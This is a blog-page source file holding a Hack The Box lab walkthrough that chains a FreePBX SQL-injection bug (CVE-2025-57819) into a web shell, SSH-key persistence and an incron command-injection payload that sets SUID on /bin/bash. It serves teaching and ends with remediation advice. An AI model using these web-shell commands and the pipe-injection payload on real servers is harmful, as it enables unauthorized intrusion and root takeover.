@@ -1,0 +1,379 @@
+export const frontmatter = {
+  title: "Hack The Box Connected Machine Writeup",
+  slug: "hack-the-box-connected-machine-writeup",
+  category: "HTB Machine",
+  description:
+    "A detailed walkthrough of exploiting CVE-2025-57819 in FreePBX to gain unauthenticated remote code execution, establish SSH access, and escalate privileges to root through an insecure incron configuration.",
+  date: "2026-12-13",
+};
+
+export const metadata = {
+  title:
+    "HackTheBox Connected Writeup – FreePBX RCE & Root Privilege Escalation | loxcalhost",
+  description:
+    "HackTheBox Connected machine walkthrough covering FreePBX CVE-2025-57819 exploitation, unauthenticated RCE, SSH persistence, and root privilege escalation through incron command injection.",
+};
+
+## Introduction
+
+This report documents the security assessment and successful exploitation chain executed against a target Linux deployment running **FreePBX v16.0.40.7**. FreePBX is a widely adopted web-based graphical user interface (GUI) designed to administer Asterisk, an open-source Voice over IP (VoIP) and telephony engine.
+
+The objective of this assessment was to establish an unauthenticated foothold on the server and escalate privileges to root. This writeup details how an unauthenticated input validation flaw in a critical FreePBX module was leveraged alongside an insecure execution pattern within a root-privileged system scheduler (`incron`) to achieve a full compromise of the target system.
+
+## Overview
+
+The target machine `connected.htb` hosts a vulnerable instance of **FreePBX v16.0.40.7**. The assessment identified an unauthenticated Remote Code Execution (RCE) vulnerability (**CVE-2025-57819**) within the `/admin/ajax.php` endpoint, which was exploited to deploy a web shell and gain initial access as the unprivileged asterisk user. Privilege escalation to root was subsequently achieved by abusing the system's `incron` service. A flawed input sanitization mechanism in the `/usr/bin/sysadmin_manager` PHP script allowed for command injection via a maliciously crafted filename interacting with a monitored incron directory. This bypass resulted in the execution of arbitrary commands as root, allowing for the creation of aSUID binary and total system compromise.
+
+## Attack Chain
+The exploitation path followed a sequential, six-stage methodology:
+
+1. **Reconnaissance:** Enumeration of exposed HTTP services identified an outdated, vulnerable deployment of FreePBX v16.0.40.7.
+2. **Authentication Bypass & SQL Injection:** Crafted HTTP GET requests bypassed session validation at the `/admin/ajax.php` endpoint, routing unsanitized input directly into database queries.
+3. **Execution & Foothold:** The SQL injection was leveraged to insert malicious system commands into the FreePBX cron_jobs table. The native OS cron executed these jobs, deploying a persistent PHP web shell.
+4. **Persistence:** The web shell was utilized to create an `.ssh` directory and inject a public SSH key into the asterisk user's `authorized_keys` file, establishing a stable, interactive terminal session.
+5. **Internal Enumeration:** Process and filesystem analysis revealed the incrond service running as `root`, configured to evaluate specific filename structures within `/var/spool/asterisk/incron/`.
+6. **Privilege Escalation:** A logic flaw in the event-handling script's sanitization routine was exploited. By creating a dynamically parsed `CONTENTS` file containing the pipe (`|`) character, the execution flow was hijacked to assign SUID permissions to `/bin/bash`, yielding a root shell.
+
+## Setup
+
+First, download the VPN configuration file from the platform and establish a connection using OpenVPN:
+```
+sudo openvpn release_arena_au-release-1.ovpn
+```
+
+To confirm that the target machine is reachable across the VPN, we can send a few ICMP echo requests using `ping`:
+```
+ping -c 4 10.129.211.173
+```
+
+Output:
+```
+PING 10.129.211.173 (10.129.211.173) 56(84) bytes of data.
+64 bytes from 10.129.211.173: icmp_seq=1 ttl=63 time=421 ms
+64 bytes from 10.129.211.173: icmp_seq=2 ttl=63 time=326 ms
+64 bytes from 10.129.211.173: icmp_seq=3 ttl=63 time=321 ms
+64 bytes from 10.129.211.173: icmp_seq=4 ttl=63 time=464 ms
+
+--- 10.129.211.173 ping statistics ---
+4 packets transmitted, 4 received, 0% packet loss, time 4005ms
+rtt min/avg/max/mdev = 321.309/389.471/463.610/56.309 ms
+```
+
+Navigating to the target IP address (`10.129.211.173`) in a web browser triggers an automatic redirect to `http://connected.htb`. However, the connection fails, and the page does not load.
+
+> **Note:** Because `connected.htb` is a private, unregistered domain, public DNS servers cannot resolve it. We must manually map the target IP to this hostname locally so our system knows where to route the request.
+
+We can resolve this by appending the IP and domain to our local `/etc/hosts` file:
+```
+echo '10.129.211.173    connected.htb' | sudo tee -a /etc/hosts
+```
+
+Once this entry is added, refreshing the browser allows the domain to resolve properly, granting us access to the web application.
+
+## Enumeration
+
+We begin our enumeration with a port scan using Nmap to identify open ports and the services running on the target machine:
+```
+nmap -sV 10.129.211.173 -oA scans/full_port_scan
+```
+
+Output:
+```
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-06-07 14:59 IST
+Nmap scan report for connected.htb (10.129.211.173)
+Host is up (0.49s latency).
+Not shown: 997 filtered tcp ports (no-response)
+PORT    STATE SERVICE  VERSION
+22/tcp  open  ssh      OpenSSH 7.4 (protocol 2.0)
+80/tcp  open  http     Apache httpd 2.4.6 ((CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16)
+443/tcp open  ssl/http Apache httpd 2.4.6 ((CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16)
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 34.94 seconds
+```
+
+Based on the Nmap results, the target is running Ubuntu Linux and has three accessible ports:
+- **Port 22 (SSH):** OpenSSH 7.4
+- **Port 80 (HTTP) and Port 443:** Apache 2.4.6
+
+By navigating to `http://connected.htb`, we can identify from the footer that the application is running **FreePBX v16.0.40.7**. Further research reveals that this version is vulnerable to [**CVE-2025-57819**](https://nvd.nist.gov/vuln/detail/CVE-2025-57819), an authentication bypass vulnerability that can ultimately lead to remote code execution, making it a viable attack vector for further exploitation.
+
+## Foothold
+
+The vulnerability originates within the unauthenticated AJAX handler of the FreePBX administrative interface, specifically located at the `/admin/ajax.php` endpoint. When an HTTP request is submitted to this endpoint with the `module` parameter explicitly set to `FreePBX\modules\endpoint\ajax`, the application routes the request directly to the backend logic of the Endpoint Manager module.
+
+The core flaw resides in the insecure processing of the `template`, `model`, and `brand` HTTP GET parameters. The root cause of this vulnerability is the insufficient sanitization and validation of user-supplied data within these parameters before they are passed to the database layer.
+
+Because the application fails to utilize secure database abstraction methods (such as parameterized queries) for these specific inputs, an unauthenticated attacker can inject arbitrary SQL commands. This lack of sanitization allows a threat actor to perform unauthorized database manipulation, which can be leveraged to forge administrative access to the FreePBX interface and ultimately achieve Remote Code Execution (RCE) on the underlying host system.
+
+A publicly available PoC for CVE-2025-57819 was obtained from GitHub:
+```
+git clone https://github.com/watchtowrlabs/watchTowr-vs-FreePBX-CVE-2025-57819
+```
+
+The exploit was then executed against the target:
+```
+python3 watchTowr-vs-FreePBX-CVE-2025-57819.py -H http://connected.htb
+```
+
+Output:
+```
+                         __         ___  ___________                   
+         __  _  ______ _/  |__ ____ |  |_\__    ____\____  _  ________ 
+         \ \/ \/ \__  \    ___/ ___\|  |  \|    | /  _ \ \/ \/ \_  __ \
+          \     / / __ \|  | \  \___|   Y  |    |(  <_> \     / |  | \/
+           \/\_/ (____  |__|  \___  |___|__|__  | \__  / \/\_/  |__|   
+                                  \/          \/     \/                            
+          
+        watchTowr-vs-FreePBX-CVE-2025-57819.py
+        (*) CVE-2025-57819 Detection Artifact Generator: FreePBX Auth Bypass + SQL Injection to RCE
+
+          - Piotr and Sonny of watchTowr
+
+[+] FreePBX CVE-2025-57819 Detection Artifact Generator started
+[+] Sending exploit request
+[+] Waiting 2 minutes for DAG script to be created
+[+] VULNERABLE - webshell found: http://connected.htb/this-is-an-ioc-not-actually-watchTowr-a6z9nu284z.php?cmd=hostname
+[+] Cleaning.sh malicious cron_job - please confirm manually that there is no malicious entries in asterisk.cron_jobs table
+```
+
+At this point, we have achieved remote command execution through the deployed web shell:
+```text
+http://connected.htb/this-is-an-ioc-not-actually-watchTowr-a6z9nu284z.php?cmd=hostname
+```
+
+Rather than relying on the web shell for further interaction, it is more convenient to establish a stable SSH session. To do so, we can add our public SSH key to the target user's `~/.ssh/authorized_keys` file.
+
+> **NOTE:** This exploit methodology assumes the target service is running under the context of a standard system user account rather than an unprivileged account like `nobody`. If the service were executing as `nobody`, persistent SSH access via this specific vector would be unfeasible, as the `nobody` user typically lacks a valid home directory (`~/`) and the necessary permissions to write to or modify standard user home paths.
+
+The following requests create the `.ssh` directory, append our public key, and set the appropriate permissions:
+```text
+http://connected.htb/this-is-an-ioc-not-actually-watchTowr-a6z9nu284z.php?cmd=mkdir -p ~/.ssh
+http://connected.htb/this-is-an-ioc-not-actually-watchTowr-a6z9nu284z.php?cmd=echo "▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇" >> ~/.ssh/authorized_keys
+http://connected.htb/this-is-an-ioc-not-actually-watchTowr-a6z9nu284z.php?cmd=chmod 700 ~/.ssh
+http://connected.htb/this-is-an-ioc-not-actually-watchTowr-a6z9nu284z.php?cmd=chmod 600 ~/.ssh/authorized_keys
+```
+
+> **Note:** If your public key contains a `+` character, it may be interpreted incorrectly when passed through the vulnerable parameter. In that case, either generate a new key pair or upload the key in an encoded format and decode it on the target before appending it to `authorized_keys`.
+
+With the key in place, we can connect via SSH:
+```bash
+ssh -i key asterisk@10.129.211.173
+```
+
+Once connected, retrieve the user flag:
+```bash
+cat /home/asterisk/user.txt
+```
+
+Output:
+```text
+▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇
+```
+
+## Privilege Escalation
+
+**incron** is a Linux service that executes commands in response to filesystem events.
+
+We can verify that the `incron` service is actively running using the following command:
+```bash
+systemctl status incrond
+```
+
+Output:
+```text
+_ incrond.service - Inotify System Scheduler                                                                                     
+   Loaded: loaded (/usr/lib/systemd/system/incrond.service; enabled; vendor preset: disabled)                                    
+   Active: active (running) since Sun 2026-06-07 11:49:58 UTC; 3h 7min ago                                                       
+  Process: 746 ExecStart=/usr/sbin/incrond (code=exited, status=0/SUCCESS)                                                       
+ Main PID: 750 (incrond)                                                                                                         
+   CGroup: /system.slice/incrond.service                                                                                         
+           └─750 /usr/sbin/incrond
+```
+
+Alternatively, we can check the running processes:
+```bash
+ps aux | grep incron
+```
+
+Output:
+```text
+root        750  0.0  0.0  15044  2876 ?        Ss   11:49   0:00 /usr/sbin/incrond
+```
+
+Inspecting the contents of the `/var/spool/incron/` directory yields the following:
+```text
+total 4
+drwxr-xr-x.  2 root root  18 Nov 30  2025 .
+drwxr-xr-x. 13 root root 158 Nov 30  2025 ..
+-rw-r--r--.  1 root root   2 Nov 30  2025 root
+```
+
+The presence of a file named `root` strongly suggests that an incron table exists for the `root` user.
+
+We can inspect the global incron configurations by executing:
+```bash
+cat /etc/incron.d/*
+```
+
+Output:
+```text
+/var/spool/asterisk/sysadmin/vpnget IN_CLOSE_WRITE /usr/sbin/sysadmin_openvpn -d
+/var/spool/asterisk/sysadmin/intrusion_detection_stop IN_CLOSE_WRITE /etc/init.d/fail2ban stop
+/var/spool/asterisk/sysadmin/update_system_cron IN_CLOSE_WRITE /usr/sbin/sysadmin_update_set_cron
+/var/spool/asterisk/sysadmin/portmgmt_setup IN_CLOSE_WRITE /usr/sbin/sysadmin_portmgmt
+/var/spool/asterisk/sysadmin/wanrouter_restart IN_CLOSE_WRITE /usr/sbin/sysadmin_wanrouter_restart
+/var/spool/asterisk/sysadmin/dahdi_restart IN_CLOSE_WRITE /usr/sbin/sysadmin_dahdi_restart
+/usr/local/asterisk/ha_trigger IN_CLOSE_WRITE /usr/sbin/sysadmin_ha
+/usr/local/asterisk/incron IN_CLOSE_WRITE /usr/bin/sysadmin_manager --local $#
+
+/var/spool/asterisk/incron IN_MODIFY,IN_ATTRIB,IN_CLOSE_WRITE /usr/bin/sysadmin_manager $#
+```
+
+Each configuration line follows a specific structure: `[PATH TO WATCH] [EVENT TRIGGER] [COMMAND TO EXECUTE]`. In the output above, the `$#` variable dynamically represents the name of the file that triggered the event.
+
+Further analysis of the executed script, `/usr/bin/sysadmin_manager`, reveals several key mechanisms:
+```php
+// No?  How about modulename.hookname.params?
+if (!preg_match('/^([\w_]+)\.([\w-]+)(?:\.(.+))?$/', $request, $parts)) {
+        syslog(LOG_ERR, "Invalid hook format");
+        exit;
+}
+```
+
+This regular expression mandates that the triggering filename must consist of two or three parts, separated by periods (`.`)
+```php
+if (isset($parts[3])) {
+        // Is this the magic string 'CONTENTS'? If so, load the contents
+        // from our file handle (up to 4k)
+        if ($parts[3] === "CONTENTS") {
+                $params = fread($fh, 4096);
+        } else {
+                $params = $parts[3];
+        }
+}
+```
+This segment indicates that if the third part of the filename is exactly the string `CONTENTS`, the script will open the triggered file and read up to 4,096 characters from within it, storing this data in the `$params` variable. This mechanism likely exists as a workaround for Linux filename length limits and parsing issues caused by spaces or special characters in `incron`.
+
+We cannot simply supply an arbitrary filename like `fake.script.CONTENTS` because the script enforces rigorous cryptographic checks:
+```php
+$sigfile = "/var/www/html/admin/modules/$module/module.sig";
+$hookfile = "/var/www/html/admin/modules/$module/hooks/$hook";
+
+if (!file_exists($sigfile) || !file_exists($hookfile)) {
+        exit; // (Simplified for readability)
+}
+```
+
+It hashes the targeted hook file and verifies it against a predefined signature:
+```php
+if (hash_file('sha256', $hookfile) !== $verify['hashes'][$signame]) {
+        syslog(LOG_ERR, "Hash mismatch of $hookfile. Can't run");
+        exit;
+}
+```
+
+The script calculates the SHA-256 hash of the requested hook file and compares it to a master signature file provided by the developers (Sangoma). If a fake file is specified or an existing file is modified, the hash verification will fail, causing the script to terminate.	
+
+Consequently, we must leverage a legitimate, unmodified hook file already present on the system. A list of valid hooks can be identified by searching the modules directory:
+```php
+/var/www/html/admin/modules/adv_recovery/hooks/logrotate
+/var/www/html/admin/modules/adv_recovery/hooks/post-switchover
+...[Truncated for brevity]...
+/var/www/html/admin/modules/firewall/hooks/updateinterfaces
+...[Truncated for brevity]...
+/var/www/html/admin/modules/zulu/hooks/logrotate
+```
+
+Before the script executes the constructed command, it attempts to sanitize our input (`$params`) to prevent command injection:
+```php
+if (preg_match('/[^\x20-\x7e]/', $params, $out)) {
+        exit;
+}
+```
+
+The first filter checks for and rejects any non-printable characters (including newlines).
+```php
+if (preg_match('/[`\'"$><&;]/', $params)) {
+        syslog(LOG_ERR, "Detected invalid char...");
+        exit;
+}
+```
+The second filter successfully blocks backticks, quotes, redirects, background operators, and the semicolon command separator. However, it fails to block the pipe character (`|`), which can be used to chain commands by passing the output of one command as input to another.
+
+If the input passes these sanitization checks, it reaches the final execution line of the script:
+```php
+system("$hookfile $params");
+```
+
+The PHP `system()` function passes the constructed string directly to `/bin/sh` to be executed with root privileges. Because of the pipe character, the system will execute the legitimate script on the left and pipe its output to our malicious command on the right.
+
+Therefore, we need to craft a filename that triggers incron, passes the PHP regex validations, and references a valid file to bypass the GPG signature check.
+
+The safest hook to use is `/var/www/html/admin/modules/firewall/hooks/updateinterfaces`. This script simply refreshes the network interface lists for the firewall without restarting the network or rebooting the server. For this payload, the module name is `firewall`, the hook name is `updateinterfaces`, and the required suffix is `CONTENTS`.
+
+This makes our targeted filename: `firewall.updateinterfaces.CONTENTS`.
+
+> **NOTE:** Choosing hooks such as `poweroff` or `reboot` is dangerous. In real-world scenarios, executing these would result in a Denial of Service (DoS) by taking the target offline and terminating our current session.
+
+The final payload command is:
+```bash
+echo -n " | chmod 4755 /bin/bash" > /var/spool/asterisk/incron/firewall.updateinterfaces.CONTENTS
+```
+The `-n` flag is required because echo appends a hidden newline character (`\n`) by default, which would trigger the non-printable character filter and terminate the script.
+
+Once executed, the following chain of events occurs:
+1. `incron` detects the new file `firewall.updateinterfaces.CONTENTS` and passes it as an argument to `/usr/bin/sysadmin_manager`.
+2. The PHP script validates the `firewall/hooks/updateinterfaces` file against its GPG signature successfully.
+3. Recognizing the CONTENTS suffix, the script reads the file's contents, assigning ` | chmod 4755 /bin/bash` to the `$params` variable.
+4. The `$params` string passes the character sanitization checks (as it contains no semicolons or newlines).
+5. The script executes the final `system("$hookfile $params")`; command.
+
+The exact string passed to the system shell is:
+```bash
+/var/www/html/admin/modules/firewall/hooks/updateinterfaces | chmod 4755 /bin/bash
+```
+
+The shell safely runs the firewall update and immediately executes `chmod 4755 /bin/bash`. We can then spawn a privileged shell using `/bin/bash -p` to gain root access:
+```bash
+bash-4.2# whoami
+root
+```
+
+Finally, we can retrieve the root flag:
+```bash
+cat /root/root.txt
+```
+
+Output:
+```text
+▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇▇
+```
+
+## Remediation & Recommendations
+
+1. **Apply Security Patches:** Immediately update FreePBX to the latest stable version provided by the vendor to remediate **CVE-2025-57819**. Ensure all modules, particularly the Endpoint Manager, are fully updated.
+2. **Secure System Calls:** Refactor the `/usr/bin/sysadmin_manager` script to avoid using the PHP `system()` function. If external system commands must be executed, utilize `escapeshellarg()` to strictly enforce argument boundaries, or transition to a safer execution method like exec() with strict parameterization.
+3. **Enhance Input Validation:** Update the regex filters within the sysadmin_manager script to implement an allow-list approach for inputs rather than a flawed block-list. If a block-list must be maintained, it must explicitly deny the pipe character (`|`), ampersands (`&`), and all other shell metacharacters used for command chaining.
+4. **Restrict incron Access:** Review the directories monitored by incron jobs running under the `root` context. Ensure that directories like `/var/spool/asterisk/incron/` have strict ownership and write permissions to prevent unprivileged users (such as the `asterisk` or `www-data` user) from triggering system-level tasks or writing arbitrary content into the spool directory.
+5. **Database Abstraction:** Ensure all database interactions within FreePBX custom modules utilize prepared statements or parameterized queries to prevent SQL injection attacks.
+
+## MITRE ATT&CK Mapping
+
+- **Initial Access - T1190 (Exploit Public-Facing Application):** Exploited CVE-2025-57819 in the FreePBX web interface.
+- **Execution - T1059.004 (Command and Scripting Interpreter: Unix Shell):** Used a PHP web shell and `/bin/sh` to execute arbitrary system commands.
+- **Persistence - T1098.004 (Account Manipulation: SSH Authorized Keys):** Wrote an SSH public key to `~/.ssh/authorized_keys` to maintain access as the `asterisk` user.
+- **Privilege Escalation - T1546 (Event Triggered Execution):** Abused the Linux `incron` service to trigger a malicious payload based on a filesystem write event.
+- **Privilege Escalation - T1548.001 (Abuse Elevation Control Mechanism: Setuid and Setgid):** Escaped the command filter to assign SUID permissions to `/bin/bash`, resulting in root privileges.
+- **Defense Evasion - T1036 (Masquerading):** Utilized the legitimate `firewall.updateinterfaces` filename structure to bypass the application's internal GPG signature validation.
+
+
+
+
+
+
+
+
+
+
+
